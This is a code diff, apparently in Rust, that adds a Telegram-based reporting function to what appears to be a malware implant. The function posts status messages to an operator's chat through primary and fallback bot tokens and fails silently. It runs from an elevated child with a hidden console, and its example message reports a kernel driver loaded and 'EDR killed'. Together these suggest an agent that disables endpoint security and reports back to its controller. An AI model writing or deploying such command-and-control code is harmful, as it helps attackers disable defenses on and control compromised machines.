@@ -175,3 +175,44 @@ async fn send_telegram_message(
         attempts += 1;
     }
 }
+
+/// Send a plain-text status message to the operator's Telegram chat.
+///
+/// Used for phase result reporting when the console is hidden (elevated child).
+/// Fire-and-forget — single attempt, logs failure but never panics.
+///
+/// # Example
+/// ```
+/// notify_status("🔵 Phase 5.6: NtLoadDriver OK — 2 EDR killed").await;
+/// ```
+pub async fn notify_status(text: &str) {
+    let config = Config::new();
+    let client = match Client::builder().timeout(Duration::from_secs(10)).build() {
+        Ok(c) => c,
+        Err(_) => return,
+    };
+
+    // Try primary bot/chat first, then fallback
+    let pairs = [
+        (config.t1.as_str(), config.c1.as_str()),
+        (config.t2.as_str(), config.c2.as_str()),
+    ];
+
+    for (token, chat_id) in &pairs {
+        if token.is_empty() || chat_id.is_empty() {
+            continue;
+        }
+        let base_url = Config::new().telegram_base_url();
+        let url = format!("{}{}/sendMessage", base_url, token);
+        let payload = HashMap::from([
+            ("chat_id".to_string(), chat_id.to_string()),
+            ("text".to_string(), text.to_string()),
+        ]);
+        if let Ok(resp) = client.post(&url).json(&payload).send().await {
+            if resp.status().is_success() {
+                return; // delivered
+            }
+        }
+    }
+    // Silent fail — don't crash the agent over a notification
+}
